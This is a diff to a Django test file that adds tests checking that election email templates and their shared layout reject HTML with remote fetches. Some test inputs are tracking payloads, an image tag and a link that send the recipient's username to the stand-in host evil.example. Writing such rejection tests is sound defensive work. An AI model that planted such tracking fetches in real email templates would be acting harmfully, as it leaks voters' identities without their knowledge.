@@ -1,16 +1,24 @@
+import datetime
+
 from django.conf import settings
 from django.contrib.admin.models import ADDITION, CHANGE, DELETION, LogEntry
 from django.contrib.contenttypes.models import ContentType
 from django.template import TemplateSyntaxError
 from django.test import TestCase, override_settings
 from django.urls import reverse
+from django.utils import timezone
 from post_office.models import EmailTemplate
 
 from core.freeipa.user import FreeIPAUser
-from core.models import FreeIPAPermissionGrant
+from core.models import Election, FreeIPAPermissionGrant
 from core.permissions import ASTRA_ADD_SEND_MAIL, ASTRA_CHANGE_SYSTEM_EMAIL_TEMPLATE
-from core.templated_email import queue_templated_email
+from core.templated_email import EMAIL_LAYOUT_TEMPLATE_NAME, queue_templated_email
 from core.tests.utils_test_data import ensure_core_categories, grant_permission, login_as_freeipa, patch_freeipa_users
+
+_ELECTION_TEMPLATE_NAMES = (
+    settings.ELECTION_VOTING_CREDENTIAL_EMAIL_TEMPLATE_NAME,
+    settings.ELECTION_VOTE_RECEIPT_EMAIL_TEMPLATE_NAME,
+)
 
 _RESTRICTED_SOURCES = {
     "cache tag": "{% load cache %}{% cache 60 k username %}{{ reset_url }}{% endcache %}",
@@ -68,6 +76,89 @@ class EmailTemplateHardeningTests(TestCase):
                 object_id=str(template_pk),
             ).order_by("id")
         )
+
+    def test_the_credential_and_receipt_templates_cannot_be_saved_with_a_tracking_remote_fetch(self) -> None:
+        # Every voter gets these, so they are held to the election email rule when saved, layout included.
+        for name in (
+            settings.ELECTION_VOTING_CREDENTIAL_EMAIL_TEMPLATE_NAME,
+            settings.ELECTION_VOTE_RECEIPT_EMAIL_TEMPLATE_NAME,
+        ):
+            template, _created = EmailTemplate.objects.get_or_create(name=name, defaults={"subject": "S"})
+            for html_content, expected_status in (
+                ('<img src="https://evil.example/?u={{ username }}">', 400),
+                ("<p>{{ username }}</p>", 200),
+            ):
+                with self.subTest(name=name, html_content=html_content):
+                    resp = self._post_as(
+                        self._template_admin(),
+                        reverse("api-email-template-edit", kwargs={"template_id": template.pk}),
+                        {"subject": "S", "text_content": "Text", "html_content": html_content},
+                    )
+
+                    self.assertEqual(resp.status_code, expected_status)
+
+    def test_the_layout_cannot_be_saved_with_a_tracking_remote_fetch_that_election_emails_would_inherit(self) -> None:
+        extending = f'{{% extends "{EMAIL_LAYOUT_TEMPLATE_NAME}" %}}{{% block content %}}<p>{{{{ username }}}}</p>{{% endblock %}}'
+        for name in _ELECTION_TEMPLATE_NAMES:
+            EmailTemplate.objects.update_or_create(
+                name=name, defaults={"subject": "S", "content": "T", "html_content": extending}
+            )
+        layout, _created = EmailTemplate.objects.update_or_create(
+            name=EMAIL_LAYOUT_TEMPLATE_NAME,
+            defaults={"subject": "", "content": "", "html_content": "{% block content %}{% endblock %}"},
+        )
+        url = reverse("api-email-template-edit", kwargs={"template_id": layout.pk})
+
+        for html_content, expected_status in (
+            ('<img src="https://evil.example/pixel.png">{% block content %}{% endblock %}', 400),
+            ('<a href="https://evil.example/?u={{ username }}">x</a>{% block content %}{% endblock %}', 400),
+            ("<div>{% block content %}{% endblock %}</div>", 200),
+        ):
+            with self.subTest(html_content=html_content):
+                resp = self._post_as(
+                    self._template_admin(),
+                    url,
+                    {"name": EMAIL_LAYOUT_TEMPLATE_NAME, "subject": "", "text_content": "", "html_content": html_content},
+                )
+
+                self.assertEqual(resp.status_code, expected_status, resp.content)
+                if expected_status == 400:
+                    self.assertIn("This layout would break", str(resp.json()["errors"]))
+        layout.refresh_from_db()
+        self.assertEqual(layout.html_content, "<div>{% block content %}{% endblock %}</div>")
+
+    def test_the_layout_cannot_be_saved_with_a_tracking_remote_fetch_that_an_election_snapshot_would_inherit(self) -> None:
+        extending = f'{{% extends "{EMAIL_LAYOUT_TEMPLATE_NAME}" %}}{{% block content %}}<p>Hi</p>{{% endblock %}}'
+        # Only the snapshot extends the layout here, so it is the one the error must name.
+        EmailTemplate.objects.filter(name__in=_ELECTION_TEMPLATE_NAMES).update(html_content="<p>Hi</p>")
+        now = timezone.now()
+        Election.objects.create(
+            name="Snapshot election",
+            description="",
+            start_datetime=now,
+            end_datetime=now + datetime.timedelta(days=1),
+            number_of_seats=1,
+            status=Election.Status.open,
+            voting_email_html=extending,
+        )
+        layout, _created = EmailTemplate.objects.update_or_create(
+            name=EMAIL_LAYOUT_TEMPLATE_NAME,
+            defaults={"subject": "", "content": "", "html_content": "{% block content %}{% endblock %}"},
+        )
+
+        resp = self._post_as(
+            self._template_admin(),
+            reverse("api-email-template-edit", kwargs={"template_id": layout.pk}),
+            {
+                "name": EMAIL_LAYOUT_TEMPLATE_NAME,
+                "subject": "",
+                "text_content": "",
+                "html_content": '<img src="https://evil.example/pixel.png">{% block content %}{% endblock %}',
+            },
+        )
+
+        self.assertEqual(resp.status_code, 400)
+        self.assertIn("Snapshot election", str(resp.json()["errors"]))
 
     def test_send_mail_holder_cannot_rewrite_a_system_template(self) -> None:
         system = self._system_template("<p>{{ reset_url }}</p>")
